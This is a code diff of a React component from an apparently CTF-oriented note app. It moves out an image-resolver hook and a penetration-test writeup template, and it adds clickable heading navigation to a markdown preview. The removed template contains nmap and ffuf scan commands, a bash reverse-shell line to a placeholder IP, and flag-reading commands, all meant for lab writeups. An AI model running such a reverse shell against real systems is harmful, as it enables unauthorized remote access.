@@ -1,160 +1,17 @@
-import React, { useDeferredValue, useEffect, useMemo, useState } from 'react';
+import React, { useDeferredValue, useMemo, useRef } from 'react';
 import { BookOpen, Eye, Plus, Search, X } from 'lucide-react';
 import { m } from 'framer-motion';
 import { GlobalVariables, Machine } from '../../types';
 import { useCtfStore } from '../../store/useCtfStore';
 import { TACTICAL_SPRING } from '../../utils/motionTokens';
-import { IMAGE_URL_SCHEME, getImage } from '../../utils/imageStore';
 import { interpolateCommand } from '../../utils/helpers';
 import { CptsNoteEntry } from '../../utils/obsidianManualUtils';
+import { slugifyHeading } from '../../utils/workspaceLinkInterceptor';
 import { resolveMachineTargetIp } from '../../hooks/useActiveTargetIp';
+import { useResolvedImageUrls } from '../../hooks/useResolvedImageUrls';
 import { ScrollFade } from '../common/ScrollFade';
 import { ObsidianMarkdownBody } from '../cheatsheet/ObsidianMarkdownBody';
-
-const IMAGE_ID_REGEX = /zerobox-img:\/\/([A-Za-z0-9_-]+)/g;
-type ImageUrlMap = ReadonlyMap<string, string | null>;
-
-/**
- * Resolves `zerobox-img://` ids in the Markdown to object URLs. Every URL created for an id set is
- * revoked when the set changes or the component unmounts.
- */
-const useResolvedImageUrls = (content: string, profileId: string): ImageUrlMap => {
-  const idsKey = useMemo(() => {
-    if (!content.includes(IMAGE_URL_SCHEME)) return '';
-    return Array.from(new Set(Array.from(content.matchAll(IMAGE_ID_REGEX), (m) => m[1]))).sort().join(',');
-  }, [content]);
-  const [urls, setUrls] = useState<ImageUrlMap>(() => new Map());
-
-  useEffect(() => {
-    if (!idsKey) {
-      setUrls((prev) => (prev.size === 0 ? prev : new Map()));
-      return;
-    }
-    let cancelled = false;
-    const created: string[] = [];
-    (async () => {
-      const next = new Map<string, string | null>();
-      for (const id of idsKey.split(',')) {
-        try {
-          const blob = await getImage(profileId, id);
-          if (cancelled) return;
-          if (blob) {
-            const url = URL.createObjectURL(blob);
-            created.push(url);
-            next.set(id, url);
-          } else {
-            next.set(id, null);
-          }
-        } catch {
-          if (cancelled) return;
-          next.set(id, null);
-        }
-      }
-      if (!cancelled) setUrls(next);
-    })();
-    return () => {
-      cancelled = true;
-      created.forEach((u) => URL.revokeObjectURL(u));
-    };
-  }, [idsKey, profileId]);
-
-  return urls;
-};
-
-export function generateWriteupTemplate(m: Machine): string {
-  const today = new Date().toISOString().slice(0, 10);
-  const tagsList = m.tags.length > 0 ? m.tags.join(', ') : 'ctf, pentest, writeup';
-
-  return `---
-title: "${m.platform || 'CTF'} Writeup - ${m.name}"
-target_ip: "${m.ip}"
-platform: "${m.platform}"
-os: "${m.os}"
-difficulty: "${m.difficulty}"
-status: "${m.status}"
-user_flag: "${m.userFlag || 'FLAG{...}'}"
-root_flag: "${m.rootFlag || 'FLAG{...}'}"
-time_spent: "${Math.round(m.timeSpentSeconds / 60)} minutes"
-tags: [${tagsList}]
-date: "${today}"
-author: "ZeroBox Operator"
----
-
-# ${m.name} - Writeup & Penetration Testing Report
-**Target IP:** \`${m.ip}\` | **OS:** ${m.os} | **Platform:** ${m.platform} | **Difficulty:** ${m.difficulty}
-
----
-
-## 1. Executive Summary & Difficulty Breakdown
-- **Initial Foothold Vector:** [Brief summary of initial vulnerability, e.g. SQL Injection / LFI / Deserialization]
-- **Privilege Escalation Vector:** [Brief summary of root escalation, e.g. SUID binary / Sudo misconfiguration / ADCS]
-- **Perceived Rating:** ${m.difficulty} (Official) vs ${m.perceivedDifficulty || m.difficulty} (Perceived)
-
----
-
-## 2. Reconnaissance & Nmap Scan Results
-### TCP All-Ports Scan
-\`\`\`bash
-# Fast SYN and Service Version Detection
-nmap -sC -sV -Pn --min-rate 2000 -oN nmap_quick.txt ${m.ip}
-\`\`\`
-
-### Discovered Services:
-| Port | Service | Version | Notes / Attack Surface |
-| :--- | :--- | :--- | :--- |
-| 22/tcp | ssh | OpenSSH 8.4p1 | Check banner & key auth |
-| 80/tcp | http | Apache 2.4.41 | Enumerate vhosts & endpoints |
-
-### Web Directory & Endpoint Fuzzing
-\`\`\`bash
-ffuf -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -u http://${m.ip}/FUZZ -ac
-\`\`\`
-
----
-
-## 3. Vulnerability Analysis & Foothold Exploitation
-### Discovery:
-[Detail the attack vector found during enumeration]
-
-### Exploitation Proof-of-Concept:
-\`\`\`bash
-# Reverse Shell or Exploit Execution
-bash -i >& /dev/tcp/10.10.14.X/4444 0>&1
-\`\`\`
-
-### User Flag Loot:
-\`\`\`bash
-cat /home/*/user.txt
-# Flag: ${m.userFlag || 'FLAG{...}'}
-\`\`\`
-
----
-
-## 4. Privilege Escalation & Proof of Concept
-### Internal Enumeration:
-- [ ] Run LinPEAS / WinPEAS automated audit
-- [ ] Check SUID / Sudo permissions (\`sudo -l\`)
-\`\`\`bash
-sudo -l
-\`\`\`
-
-### Root Escalation:
-[Explain escalation path step by step]
-
-### Root / System Flag:
-\`\`\`bash
-cat /root/root.txt
-# Flag: ${m.rootFlag || 'FLAG{...}'}
-\`\`\`
-
----
-
-## 5. Post-Exploitation Loot & Lessons Learned
-- **Key Takeaway 1:** Always inspect source comments for credential leaks.
-- **Key Takeaway 2:** Validate wildcard expansions in scheduled crontabs.
-- **Mitigation:** Patch vulnerable services, restrict sudoers configuration, and apply least privilege principles.
-`;
-}
+export { generateWriteupTemplate } from '../../utils/writeupTemplates';
 
 export const DeferredMarkdownPreviewPane: React.FC<{ content: string; targetIp?: string }> = React.memo(
   ({ content, targetIp }) => {
@@ -165,16 +22,28 @@ export const DeferredMarkdownPreviewPane: React.FC<{ content: string; targetIp?:
     const globalVars = useCtfStore((s) => s.globalVars);
     const soundEnabled = useCtfStore((s) => s.soundEnabled);
     const imageUrls = useResolvedImageUrls(deferredContent, profileId);
+    const scrollContainerRef = useRef<HTMLDivElement>(null);
 
     const headings = useMemo(
       () =>
         deferredContent
           .split('\n')
           .filter((l) => l.startsWith('## '))
-          .map((l) => l.replace('## ', '').trim())
-          .slice(0, 6),
+          .map((l) => {
+            const label = l.replace('## ', '').trim();
+            return { label, slug: slugifyHeading(label) };
+          })
+          .slice(0, 8),
       [deferredContent],
     );
+
+    const scrollToSection = (slug: string) => {
+      const container = scrollContainerRef.current;
+      if (!container || !slug) return;
+      const safeSlug = typeof CSS !== 'undefined' && typeof CSS.escape === 'function' ? CSS.escape(slug) : slug.replace(/[^a-zA-Z0-9_-]/g, '');
+      const target = container.querySelector<HTMLElement>(`#section-${safeSlug}`);
+      target?.scrollIntoView?.({ behavior: 'smooth', block: 'start' });
+    };
 
     const { frontmatter, bodyContent } = useMemo(() => {
       const match = /^---\r?\n([\s\S]*?)\r?\n---\r?\n?/.exec(deferredContent);
@@ -195,9 +64,15 @@ export const DeferredMarkdownPreviewPane: React.FC<{ content: string; targetIp?:
             {headings.length > 0 && (
               <ScrollFade tabIndex={0} role="region" aria-label="Preview outline" className="hidden min-w-0 max-w-[26rem] items-center gap-1 xl:flex">
                 {headings.map((h, i) => (
-                  <span key={i} className="px-1.5 py-0.5 rounded bg-surface-card border border-subtle text-[11px] text-secondary whitespace-nowrap flex-shrink-0" title={h}>
-                    {h}
-                  </span>
+                  <button
+                    key={`${h.slug}-${i}`}
+                    type="button"
+                    onClick={() => scrollToSection(h.slug)}
+                    className="px-1.5 py-0.5 rounded bg-surface-card border border-subtle hover:border-strong text-[11px] text-secondary hover:text-primary whitespace-nowrap flex-shrink-0 cursor-pointer transition-colors"
+                    title={`Jump to ${h.label}`}
+                  >
+                    {h.label}
+                  </button>
                 ))}
               </ScrollFade>
             )}
@@ -210,7 +85,7 @@ export const DeferredMarkdownPreviewPane: React.FC<{ content: string; targetIp?:
         </div>
 
         {/* eslint-disable-next-line jsx-a11y/no-noninteractive-tabindex -- scrollable region must be keyboard-focusable */}
-        <div tabIndex={0} role="region" aria-label="Rendered markdown preview" className="flex-1 p-5 overflow-y-auto max-h-[calc(100vh-280px)] bg-surface-card">
+        <div ref={scrollContainerRef} tabIndex={0} role="region" aria-label="Rendered markdown preview" className="flex-1 p-5 overflow-y-auto max-h-[calc(100vh-280px)] bg-surface-card">
           {frontmatter && (
             <details className="mb-4 rounded-lg border border-subtle bg-surface-sunken text-xs">
               <summary className="flex min-h-8 cursor-pointer select-none items-center gap-1.5 px-3 font-medium text-secondary hover:text-primary">
